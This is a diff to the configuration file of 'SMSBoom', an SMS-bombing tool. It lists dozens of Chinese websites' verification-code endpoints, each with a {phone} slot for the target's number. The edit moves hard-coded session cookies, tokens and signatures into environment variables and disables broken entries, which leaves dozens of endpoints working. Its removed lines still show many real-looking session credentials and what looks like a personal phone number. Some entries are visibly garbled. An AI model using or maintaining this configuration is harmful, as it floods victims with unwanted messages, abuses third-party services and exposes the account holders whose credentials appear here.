@@ -1,24 +1,27 @@
 {
   "version": "2.0",
-  "description": "SMSBoom完整接口配置 - 从原版代码自动提取",
-  "last_updated": "2026-04-05",
+  "description": "SMSBoom完整接口配置（凭据已迁移至环境变量，结构无效接口已禁用）",
+  "last_updated": "2026-12-20",
   "total_interfaces": 96,
   "statistics": {
     "中文命名接口": 16,
     "request_url接口": 33,
     "send_sms接口": 25,
-    "send_request接口": 22
+    "send_request接口": 22,
+    "启用且结构有效": 41,
+    "其中待配置环境变量": 13,
+    "已禁用(结构无效)": 55
   },
   "interfaces": [
     {
       "name": "短信1",
-      "url": "https://ycx.cqmetro.cn//bas/mc/v1/send-sms-code",
+      "url": "https://ycx.cqmetro.cn/bas/mc/v1/send-sms-code",
       "method": "POST",
       "headers": {
         "Host": "ycx.cqmetro.cn",
         "Connection": "keep-alive",
         "charset": "utf-8",
-        "signature": "Jsz+LXqnwqX2bghxG7QmumvxMMYXtIu1E3/dgYE7qgLDdgggleV711ATvebklUEWzvppqpKTFxvK4v9uAKwaZQj+xNF4e8LCftuAh2iouphUyJqIz39JMRNS7PxvzfntiC9rh8POX84LLwvYjOzISEB2+eE1+N2+DBENnA3Pfys=",
+        "signature": "${SMSBOOM_I01_SIGNATURE}",
         "User-Agent": "Mozilla/5.0 (Linux; Android 14; V2403A Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340157 MMWEBSDK/20240404 MMWEBID/9375 MicroMessenger/Lite Luggage/4.2.3 QQ/9.2.10.29070 NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android",
         "cityid": "5000",
         "Accept-Encoding": "gzip,compress,br,deflate",
@@ -48,7 +51,7 @@
         "Host": "168api-tyxcx.zaiguahao.com",
         "Connection": "keep-alive",
         "charset": "utf-8",
-        "openid": "oV6zA6w65irzV1-yy9fI-q2XoQfs",
+        "openid": "${SMSBOOM_I02_OPENID}",
         "User-Agent": "Mozilla/5.0 (Linux; Android 14; V2403A Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340157 MMWEBSDK/20240404 MMWEBID/9375 MicroMessenger/Lite Luggage/4.2.3 QQ/9.2.10.29070 NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android",
         "content-type": "application/json",
         "Accept-Encoding": "gzip,compress,br,deflate",
@@ -63,18 +66,18 @@
     },
     {
       "name": "短信3",
-      "url": "https://wxmini.360jdt.cn/prod-api/jd-jdt-api/api/mobile/send?appType=1&mobile={phone}&openId=o8J4U7TFmwklhaNtJR-H9Yu-oryo&tenantId=100017",
+      "url": "https://wxmini.360jdt.cn/prod-api/jd-jdt-api/api/mobile/send?appType=1&mobile={phone}&openId=${SMSBOOM_I03_URL_OPENID}{SMSBOOM_I03_URL_OPENID}&tenantId=100017",
       "method": "GET",
       "headers": {
         "Host": "wxmini.360jdt.cn",
         "Connection": "keep-alive",
-        "encData": "a56e8c8506e92d2c56e4512bd86578f3c5b56e443051160ac2eda3b668295d54",
+        "encData": "${SMSBOOM_I03_ENCDATA}",
         "sec-ch-ua-platform": "\\",
         "tenantId": "100017",
         "sec-ch-ua": "\\",
         "tenant": "100017",
         "sec-ch-ua-mobile": "?1",
-        "openId": "o8J4U7TFmwklhaNtJR-H9Yu-oryo",
+        "openId": "${SMSBOOM_I03_OPENID}",
         "appType": "5",
         "User-Agent": "Mozilla/5.0 (Linux; Android 14; V2403A Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340157 MMWEBSDK/20240404 MMWEBID/9375 MicroMessenger/Lite Luggage/4.2.3 QQ/9.2.10.29070 NetType/WIFI Language/zh_CN ABI/arm64 miniProgram/wx86e099ee4d9d98cc Mobile",
         "Accept": "application/json, text/plain, */*",
@@ -103,7 +106,7 @@
         "User-Agent": "Mozilla/5.0 (Linux; Android 14; V2403A Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340157 MMWEBSDK/20240404 MMWEBID/9375 MicroMessenger/Lite Luggage/4.2.3 QQ/9.2.10.29070 NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android",
         "content-type": "application/json",
         "Accept-Encoding": "gzip,compress,br,deflate",
-        "token": "2da74f341fa94690a8e7318ab8682605oV0yQ4o5tAp-Gkp9tMFJH8YWs1oE",
+        "token": "${SMSBOOM_I04_TOKEN}",
         "Referer": "https://servicewechat.com/wxad29fbce880f2c90/31/page-frame.html"
       },
       "data_template": "\"\"{{\"phone\":\"{phone}\"}}\"\"",
@@ -181,7 +184,7 @@
         "sec-fetch-site": "same-origin",
         "sec-fetch-mode": "cors",
         "sec-fetch-dest": "empty",
-        "referer": "https://www.zzsbzswfwzx.cn/zzby/denglu?openid=ofqJg5BZKdCHk9nLte3JCXDYGupQ",
+        "referer": "https://www.zzsbzswfwzx.cn/zzby/denglu?openid=${SMSBOOM_I08_REFERER_OPENID}",
         "accept-encoding": "gzip, deflate, br, zstd",
         "accept-language": "zh-CN,zh;q=0.9,en-US;q=0.8,en;q=0.7",
         "priority": "u=1, i"
@@ -235,7 +238,7 @@
       "headers": {
         "Host": "aiop.guoli-edu.com",
         "Connection": "keep-alive",
-        "authorization": "3Y_B7bbXt6GywpKhb_hxRKa9BZpMqOA1Ir__",
+        "authorization": "${SMSBOOM_I11_AUTHORIZATION}",
         "charset": "utf-8",
         "User-Agent": "Mozilla/5.0 (Linux; Android 14; V2403A Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340157 MMWEBSDK/20240404 MMWEBID/9375 MicroMessenger/Lite Luggage/4.2.3 QQ/9.2.10.29070 NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android",
         "content-type": "application/json",
@@ -259,7 +262,7 @@
         "User-Agent": "Mozilla/5.0 (Linux; Android 14; V2403A Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340157 MMWEBSDK/20240404 MMWEBID/9375 MicroMessenger/Lite Luggage/4.2.3 QQ/9.2.10.29070 NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android",
         "content-type": "application/json",
         "Accept-Encoding": "gzip,compress,br,deflate",
-        "token": "8e555f29-3bb8-4bde-93bc-6833c4299d91",
+        "token": "${SMSBOOM_I12_TOKEN}",
         "Referer": "https://servicewechat.com/wxdce2fe3b501ec2d8/74/page-frame.html"
       },
       "data_template": "",
@@ -317,7 +320,7 @@
         "Connection": "keep-alive",
         "a": "1",
         "charset": "utf-8",
-        "salting": "1184315aad38b49e2651b59dcbd5fd72",
+        "salting": "${SMSBOOM_I15_SALTING}",
         "User-Agent": "Mozilla/5.0 (Linux; Android 14; V2403A Build/UP1A.231005.007; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/134.0.6998.136 Mobile Safari/537.36 XWEB/1340157 MMWEBSDK/20240404 MMWEBID/9375 MicroMessenger/Lite Luggage/4.2.3 QQ/9.2.10.29070 NetType/WIFI Language/zh_CN ABI/arm64 MiniProgramEnv/android",
         "content-type": "application/json",
         "Accept-Encoding": "gzip,compress,br,deflate",
@@ -349,7 +352,7 @@
       "method": "POST",
       "headers": {
         "Host": "wx2270.cnhis.cc",
-        "Cookie": "SESSION=N2JiMTU3YTMtNWZmYS00OGRjLTgyNDQtM2UwMzkwNTI1YzU4",
+        "Cookie": "${SMSBOOM_I17_COOKIE}",
         "Accept": "application/json, text/plain, */*",
         "userType": "TX",
         "timeStr": "1716828087532",
@@ -364,12 +367,12 @@
         "Connection": "keep-alive",
         "Content-Type": "application/x-www-form-urlencoded",
         "nonstr": "4rv5a2qk",
-        "sign": "eb61d965b36b3074d4c3dc417199fef7"
+        "sign": "${SMSBOOM_I17_SIGN}"
       },
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -380,7 +383,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -391,7 +394,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -402,7 +405,7 @@
       "data_template": ",",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -413,7 +416,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -424,7 +427,7 @@
       "data_template": "{'phone': phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -435,7 +438,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -446,7 +449,7 @@
       "data_template": "mobile={phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -457,7 +460,7 @@
       "data_template": "",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -468,7 +471,7 @@
       "data_template": "{}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -479,7 +482,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -490,7 +493,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -501,7 +504,7 @@
       "data_template": "{'mobile': phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -512,7 +515,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -534,7 +537,7 @@
       "data_template": "q=%7B%22api_version%22:%221.0.1%22,%22appid%22:121015,%22role%22:2470,%22device_name%22:%22microsoft%22,%22sec_session_id%22:%223dggIrn4e96Bc7F3d3NSHAN5v8qeqSYyvpOQqkGVnSTGqW5Dcd8NXJbXGHumbI23%22,%22policy_id_list%22:[],%22policy_name_list%22:[],%22ddfp%22:%22%22,%22lang%22:%22zh-CN%22,%22wsgenv%22:%22%22,%22cell%22:%22{phone}%22,%22country_calling_code%22:%22%2B86%22,%22code_type%22:1,%22scene%22:1%7D",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -545,7 +548,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -556,7 +559,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -567,7 +570,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -590,7 +593,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -601,7 +604,7 @@
         "Host": "12345.bosslaw.cn",
         "Origin": "https://12345.bosslaw.cn",
         "Accept-Encoding": "gzip, deflate, br",
-        "Cookie": "JSESSIONID=46123E19A9D4FBA0122D305FA60CE12D",
+        "Cookie": "${SMSBOOM_I37_COOKIE}",
         "Content-Length": "0",
         "Connection": "keep-alive",
         "Accept": "application/json, text/javascript, */*; q=0.01",
@@ -623,7 +626,7 @@
       "headers": {
         "Host": "jkzn.zdjk.tv",
         "Accept": "application/json",
-        "identification": "odtWX5g2h26ZG8wYuFlR94ciQSG4",
+        "identification": "${SMSBOOM_I38_IDENTIFICATION}",
         "Accept-Encoding": "gzip, deflate",
         "Accept-Language": "zh-cn",
         "Content-Type": "application/json",
@@ -636,7 +639,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -647,7 +650,7 @@
         "Content-Type": "application/json;charset=utf-8",
         "Origin": "https://hmb.webao99.com",
         "Accept-Encoding": "gzip, deflate, br",
-        "Cookie": "newbeijing=OTg4N2EwOTctMjkxZS00MmYwLWFjZDgtMDhhYzJkNmQzZmI3",
+        "Cookie": "${SMSBOOM_I39_COOKIE}",
         "Connection": "keep-alive",
         "Accept": "application/json, text/plain, */*",
         "User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 14_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148 MicroMessenger/8.0.46(0x18002e16) NetType/WIFI Language/zh_CN",
@@ -658,7 +661,7 @@
       "data_template": "{\"phone\": phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -674,13 +677,13 @@
         "Origin": "https://m.qshealth.com",
         "User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 14_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148 MicroMessenger/8.0.46(0x18002e16) NetType/WIFI Language/zh_CN",
         "Connection": "keep-alive",
-        "Qsc-Token": "3ef465aa925ff4467bda2bcc2a0087ceec2eb838",
+        "Qsc-Token": "${SMSBOOM_I40_QSC_TOKEN}",
         "Referer": "https://m.qshealth.com/"
       },
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -689,11 +692,11 @@
       "method": "POST",
       "headers": {
         "Host": "weixin.ngarihealth.com",
-        "Cookie": "api=WX; client-id=165070796; isNewUser=true; wx-appid=wx870abf50c6bc6da3; wx-openid=oeSjtw2qrOmReRH9wkkan-i6eVss; wx870abf50c6bc6da3=%7B%22token%22%3A%22%22%2C%22clientId%22%3A165070796%2C%22appkey%22%3A%22%22%7D; acw_tc=2f624a0b17168265021237094e28e7bc2a5f3e4e30d236e9272724103a6d67",
+        "Cookie": "${SMSBOOM_I41_COOKIE}",
         "User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 14_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148 MicroMessenger/8.0.46(0x18002e16) NetType/WIFI Language/zh_CN",
         "X-Ca-Timestamp": "1716826531160",
         "X-Region": "",
-        "X-Ca-Key": "ngari-wx",
+        "X-Ca-Key": "${SMSBOOM_I41_X_CA_KEY}",
         "X-Content-MD5": "QBg78ZbPEgJJJusq1RTYkw==",
         "Referer": "https://weixin.ngarihealth.com/weixin/wx/mp/wx870abf50c6bc6da3/index.html?code=001uhIkl2Z0jwd4hUcml2R9GtY3uhIkZ&state=STATE",
         "X-Service-Id": "eh.unLoginSevice",
@@ -710,9 +713,9 @@
         "Accept": "*/*",
         "Content-Type": "application/json",
         "Accept-Encoding": "gzip, deflate, br",
-        "X-Ca-Signature": "buChE2v7F4NWQO4JTqrkGVOGe704P0+zlrnq58mHJCI="
+        "X-Ca-Signature": "${SMSBOOM_I41_X_CA_SIGNATURE}"
       },
-      "data_template": "[phone]",
+      "data_template": "{phone}",
       "content_type": "application/json",
       "timeout": 5,
       "enabled": true,
@@ -734,12 +737,12 @@
         "Connection": "keep-alive",
         "Referer": "https://m.120.net/free",
         "Content-Length": "29",
-        "Cookie": "access_date=20240528; all_uv=20240528; authorization=eyJhbGciOiJSUzI1NiIsInR5cGUiOiJKV1QifQ.eyJhcHBpZCI6Ind4YzZlNTg2ZDVhZjM5OGQ5MSIsImlzcyI6IkhlYWx0aCBjbG91ZCIsImlhdCI6MTcxNjgyNzYwNSwiZXhwIjoxNzE5NDE5NjA1LCJmdHMiOjE3MTY4Mjc2MDV9.qram62yykIx1HR6GH3KqXGqaIyC2t7KPh93eGJTPzrLD05IR59W368-taZfkH5xClB7IMurowkpsJd8BWbW4D48Iy2Q-iUY2JT8guWqaYieNyAuM8IMi8AElasb8C4oRS2_OYIT8MoO-ajsplqpoFN-76AQzGWolui1x_rIMNiA; retoken=Px8W2C_aPHqQHasqeQCDyePypLciHNmvS4opQiRwQ9UNBvkQugOr2NwJDat049KZgEv1k2GywULQqjQU7HzqCwmoooLpgAdmAeOt9SoP5q2R8KnuLYQJOMQCi5iO61vse8KDM6YlrmvMJQQKXPrkd1FEQdsDPL3qFQ_lC60T6tA; ucaskdoc_uuid=37af683e467cd846; userinfo=bY%2B76j8zWdlgSFigCTbZir9Q4VuZh3PPWJwBvoQH8J8%3D; __jsluid_s=6fe92db569d15b7cb82753ed45cbec05"
+        "Cookie": "${SMSBOOM_I42_COOKIE}"
       },
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -759,7 +762,7 @@
       "data_template": "",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -769,7 +772,7 @@
       "headers": {
         "Host": "mpc-user.airdoc.com",
         "Connection": "keep-alive",
-        "Cookie": "ht_fantastic=767215ede05ae51d475caab2d9525e6f;SERVERID=393feef84b4a4ff9be5e4dace3bbbc40|1716829998|1716829998",
+        "Cookie": "${SMSBOOM_I44_COOKIE}",
         "content-type": "application/json",
         "Accept-Encoding": "gzip,compress,br,deflate",
         "User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 14_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148 MicroMessenger/8.0.46(0x18002e16) NetType/WIFI Language/zh_CN",
@@ -778,7 +781,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -788,7 +791,7 @@
       "headers": {
         "Host": "m.shhzcj.com",
         "Origin": "https://m.shhzcj.com",
-        "Cookie": "Hm_lpvt_640b3388cd34b0a14c8cfa4565280070=1716832579; Hm_lvt_640b3388cd34b0a14c8cfa4565280070=1716832579; acw_tc=ac11000117168325795627845ead538d3329c16d2139a8ce5c443a6c69b5c5; aliyungf_tc=33def20077e8569c96091789bd1cd73e05072d3a6b49b90aaa9188b66a7a549b",
+        "Cookie": "${SMSBOOM_I45_COOKIE}",
         "Content-Length": "0",
         "Connection": "keep-alive",
         "Accept": "application/json, text/plain, */*",
@@ -800,7 +803,7 @@
       "data_template": "",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -818,12 +821,12 @@
         "User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 14_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148 MicroMessenger/8.0.46(0x18002e16) NetType/WIFI Language/zh_CN",
         "Connection": "keep-alive",
         "Referer": "https://csswechat.jomoo.cn/index.php?g=Datement&m=Index&a=editMobile",
-        "Cookie": "HWWAFSESID=da3c2731d1c7ee1821; HWWAFSESTIME=1716834047198; PHPSESSID=abp3gqcgf9k6keeojg37qtmp6h"
+        "Cookie": "${SMSBOOM_I46_COOKIE}"
       },
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -842,7 +845,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -872,11 +875,11 @@
         "Connection": "keep-alive",
         "Content-Length": "64",
         "userId": "100244384616",
-        "WCTrustedToken": "100244384616%2C4UYAa2GLqpdYnL5Z5lJbJ%2FHjnA1F6zZuL2%2BRGaeHRus%3D",
+        "WCTrustedToken": "${SMSBOOM_I49_WCTRUSTEDTOKEN}",
         "content-type": "application/json",
         "ITX-APPID": "ZaraWechat wxd95a72c5f595b6a3",
-        "Cookie": "ITXSESSIONID=c1076db6b72f27282f2f2d20462ceea5;ITXDEVICEID=d4ec87e4df3cd8d99a40c20fc50c10d4;IDROSTA=65c777aa54c9:33601498f437adb3ef68b41a5;JSESSIONID=0000ls95QiCH5x5XR3a68DGnDJH:3aa4aakdv;_abck=F42F5663795ECD8041588D8427772F85~-1~YAAQDgWK3jYdtbiPAQAAkuARvQtNeAGfVPahJQuxjiq71/GrHo18nky+w7S/y1yYp90B2Vab8lFwGbJSr5rGJIRadCJDGyIc+1copqEiapH/XNpN2P/ZvBL5jlOra0GhIgWAqp7KktNf4zcGWV5R/YTGllMtB+e7qKonShIKfCvSCMnzWbBqB6YWBGndWPmwDQjWxq4bkUTU4oSsewWVcdpe1xvt8WD/zazZJU/S32a9wkpVcu+Ub9ok3JcEPCm5t0k0d4h/Mnk0uFM5ff2of3pW0+FaWCXh+wlBUlkhh95sks2lwgMb9GWFJQeweXKEpyhg1M6fJwmdwk+W30w9rIusW1zfxxXIgZ06iHkWF0ZH0E2s7vmd7O8~-1~-1~-1;bm_sz=28F98D70B54712C79BDDE53D3E6C586F~YAAQDgWK3jcdtbiPAQAAkuARvRfOaT2iK5rebC7uF3CHUIJ/p3PoF/V/Ofu6D22SefSqm1MOtE89ycotVNU+XcDQR46kFBsX1Vv9clCvmgbQPBHpRoWzj/+qYPov+hDRV19HP3IPf6DCfyX2TQhKuM6J8o19TLHMGUXfNvTE8TlnzzbbqnGUMomUvsIWHJw5edWYtlNl2aF6wTmqVj9IBrfglQyxdKhQlIqGhEOhOM1suzHPSncdVfikADRjDRmvC/Hk8ev8rzyoGbf+iWkTR6WKqznHjIi6lSegmrKeAsLeW8WrmcrUJcNYX+pRVBikbh7Gpgbj+q7dwDbfmIE9Hh1ozBvwexKtOsFfYE8;__mgjuuid=338277ad-e04f-4eaf-881d-73bcd1febd42",
-        "WCToken": "100244384616%2CNRdxgTAUTlYoFlE0CYfgci6DF4nFs8SrQX9Fwv49mPJmVfjUTaybcpL5mUaEUKeFmDjqeR1bJ5rzJSKnkoBVdT9Uuwwl3OAdXJvj5bEw9krKlTKOld1IhDDSsFotn9DHzeuBJzJTPNswnks0zVA%2BcFLLKDPKSd1%2F56nYvpmNOGN81UeAyGpG%2FnUaP8QjH89wVB7ybDhBg9sOy3wmzX8BJwMO2YQUedmb53wnCRmrcOKQr6vABJAJKkLg6SAvBYa1",
+        "Cookie": "${SMSBOOM_I49_COOKIE}",
+        "WCToken": "${SMSBOOM_I49_WCTOKEN}",
         "Accept-Encoding": "gzip,compress,br,deflate",
         "User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 14_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148 MicroMessenger/8.0.46(0x18002e16) NetType/WIFI Language/zh_CN",
         "Referer": "https://servicewechat.com/wxd95a72c5f595b6a3/342/page-frame.html"
@@ -884,7 +887,7 @@
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -910,12 +913,12 @@
         "Referer": "https://cps.qixin18.com/m/apps/cps/bxn1096837/product/insure?encryptInsureNum=cm98HrGWSRoJRojI5Tg6Bg&isFormDetail=1&merak_traceId=0cb083327198781a0a49L9pe4DfciD61",
         "Accept-Encoding": "gzip, deflate, br, zstd",
         "Accept-Language": "zh-CN,zh;q=0.9,en-US;q=0.8,en;q=0.7",
-        "Cookie": "nodejs_sid=s%3AJe330pDnPvmMafrtsgLGXZubqQg7Plv7.FB9kbFV89DrYQBJkYRb0UkaPNwzEQm5Trgd0yUlseOk; fed-env=production; _qxc_token_=eb81b40d-43f9-4bcf-8b57-bd165da4fad7; hz_guest_key=3x9a97LHUHZ4y3XPekPH_1754097046804_1_1015544_38625430; _bl_uid=j5mjkd0XtbvkC138scUCkhstU8yy; acw_tc=ac11000117543616244402076e006971cba05a01bd4bb140e4df5a1c961c19; merakApiSessionId=ebb083327198781a0976uqPJu53NwsTZ; beidou_jssdk_session_id=1754361629213-2069604-04d431e52fbfe1-30281942; MERAK_DEVICE_ID=54826bc105b8826c0935c7ef9cb76101; MERAK_RECALL_ID=98b083327198781a0b76EQOm7F0i9Itv; MERAK_SESSIONID_ID=0ab083327198781a0b77ccweQE49Inxl; beidoudata2015jssdkcross=%7B%22distinct_id%22%3A%22%22%2C%22first_id%22%3A%22%22%2C%22props%22%3A%7B%7D%2C%22session_id%22%3A%22%22%2C%22%24page_visit_id%22%3A%22%22%2C%22%24device_id%22%3A%22%22%2C"
+        "Cookie": "${SMSBOOM_I50_COOKIE}"
       },
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -940,12 +943,12 @@
         "Referer": "https://support.mikecrm.com/j7ctI52?_cpv=%7B%22208395996%22%3A%22http%3A%2F%2Fcn.mikecrm.com%2FozURs1%22%7D",
         "Accept-Encoding": "gzip, deflate, br, zstd",
         "Accept-Language": "zh-CN,zh;q=0.9,en-US;q=0.8,en;q=0.7",
-        "Cookie": "uvi=ERwqUZwjB1eLSXL58Ge9IHiTwzh7omkFegjCa77HG0ErxL9BsVLElvLqYLPmgOoz; mk_seed=84; MK_L_UVD=%7B%2223%22%3A%7B%22n%22%3A%22%u6551%u8D4E%22%7D%2C%2224%22%3A%2218070783632%22%2C%2231%22%3A%22%u6551%u8D4E%u7F51%u7EDC%u5B89%u5168%22%2C%2232%22%3A%22%u56FD%u5B89%22%7D; uvis=ERwqUZwjB1eLSXL58Ge9IHiTwzh7omkFegjCa77HG0ErxL9BsVLElvLqYLPmgOoz"
+        "Cookie": "${SMSBOOM_I51_COOKIE}"
       },
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -970,12 +973,12 @@
         "Referer": "https://www.dxmbaoxian.com/s/product?itemId=2000000356&channelId=dxmjr_H5-shouye-dakapian1&sourceChannel=shareMSG_wx-service-xiaochengxu-1005",
         "Accept-Encoding": "gzip, deflate, br, zstd",
         "Accept-Language": "zh-CN,zh;q=0.9,en-US;q=0.8,en;q=0.7",
-        "Cookie": "MASTATE=5SlGnVKFtSMEHBWE%2BY3emiu0ItEGdAqcf0JXKs4y6TsuDe%2BcqGcB5wk-p%3D%2Bl7ba4p9lS70Gk7Qb8CRRs5TlMG0gBa-X2qghW0ZnSqIYAt1j4pbiPn; MASTATE=5SlGnVKFtSMEHBWE%2BY3emiu0ItEGdAqcf0JXKs4y6TsuDe%2BcqGcB5wk-p%3D%2Bl7ba4p9lS70Gk7Qb8CRRs5TlMG0gBa-X2qghW0ZnSqIYAt1j4pbiPn; DXMBXID=DXMBXID8aad768c-ae20-4086-bbf4-3947cff1c214; LOG_CHANNEL_ID=dxmjr_H5-shouye-dakapian1; LOG_SESSION_ID=a0aa3c64-3e5a-4821-8c77-17473b0739a4-1754372069495; ISEE_DEVICE_ID_V2=2ab07d1621f620b1c62826f788179a94; ISEE_BIZ=11210039Kcue4BD2X_skkAPW48fHg7Q.T; 11210039Kcue4BD2X_skkAPW48fHg7Q=1754372070793; ISEE_COUNT=1102"
+        "Cookie": "${SMSBOOM_I52_COOKIE}"
       },
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -986,7 +989,7 @@
         "Host": "blue.planplus.cn",
         "Connection": "keep-alive",
         "Content-Length": "0",
-        "x-user-token": "TrpusLsAnnNeyJhbGciOiJIUzUxMiJ9.eyJleHAiOjE3NTQ1Mjk3NzAsInRoaWQiOjE3NTQ1Mjk3NzAsInRva2VuIjoie1wiZnJvbVwiOlwicGxhdGZvcm1cIixcIm9wZW5pZFwiOlwib3lLN3UwQXJMVGYybjRNR2oyc0tJYVBTX0hKd1wiLFwidW5pb25pZFwiOlwib0hlQ2NzLUFwSU05N1V2anc1a3prY1E1T3N0b1wifSJ9.o1o4upLSYY2tuiNcrJIG2r-F4DoUcw6YOana759BhzLPLmpRFXDrHKOvNPBDhijD1GKvu7vnc1MyL4BHk0iEhA",
+        "x-user-token": "${SMSBOOM_I53_X_USER_TOKEN}",
         "content-type": "application/json",
         "charset": "utf-8",
         "Referer": "https://servicewechat.com/wxd4c6c416bdab4315/51/page-frame.html",
@@ -996,7 +999,7 @@
       "data_template": "",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1021,12 +1024,12 @@
         "Referer": "https://kh.cindasc.com:9096/amao/open/views/account/index.html?uid=",
         "Accept-Encoding": "gzip, deflate, br, zstd",
         "Accept-Language": "zh-CN,zh;q=0.9,en-US;q=0.8,en;q=0.7",
-        "Cookie": "Secure; JSESSIONID=abcTrlliyi37sewFBLMJz"
+        "Cookie": "${SMSBOOM_I54_COOKIE}"
       },
       "data_template": "{",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
+      "enabled": false,
       "weight": 1
     },
     {
@@ -1037,7 +1040,7 @@
       "data_template": "{\"phoneNo\": phone}",
       "content_type": "application/json",
       "timeout": 5,
-      "enabled": true,
